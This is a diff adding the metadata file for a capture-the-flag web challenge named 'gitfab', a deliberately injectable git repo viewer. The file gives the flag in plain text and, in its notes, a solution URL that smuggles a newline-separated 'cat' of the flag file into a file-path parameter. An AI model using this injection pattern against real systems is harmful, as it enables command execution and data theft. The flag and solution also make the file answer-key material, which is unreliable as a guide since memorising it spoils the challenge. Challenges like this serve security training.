@@ -1,0 +1,33 @@
+# This is the standard metadata for a challenge with a web component.
+# In terms of file structure, please also have the following:
+#
+# - A challenge/ folder with everything needed to create the challenge assets
+# - A distfiles/ folder which contains all files (or symlinks to files) that
+#   will be attached to the challenge
+# - A solution/ folder with a working solution to the challenge (or a README.md
+#   file documenting the solution)
+
+version: 'beta1'
+name: 'gitfab'
+author: 'ron'
+flag: 'CTF{this-was-like-bit-bucket-cve-2022-36804}'
+description: |
+  I wrote this cool repo-viewer using AI! We know it's secure, because I was careful when I designed the prompt:
+
+  > * All commands below are done by shelling out to the git CLI tool using backticks (`), and parsing the output, then formatting it to display - it should take reasonable precautions to prevent shell injection (like removing common shell injection characters before performing actions)
+
+  There's definitely not going to be any shell injection here, nosiree!
+
+value: 1000 # Leave this as 1000 unless you have a reason to change it
+tags:
+  - 'Web'
+  - 'Pwn'
+  - '101'
+# This *must* be the port on which your service is listening inside the
+# container.  It *must* also return 200 for a GET / HTTP/1.1.
+port: 4567
+protocol: 'http' # accepted: http, https, tcp, udp
+flag_path: '/home/ctf/flag.txt' # Optional; but helpful for players
+notes: |
+  Easy solution: http://localhost:4567/file/test%22%0acat%20/home/ctf/flag.txt%0aecho%20%22
+replicas: 1 # Don't run replicas (note: remove this if a single instance is okay)
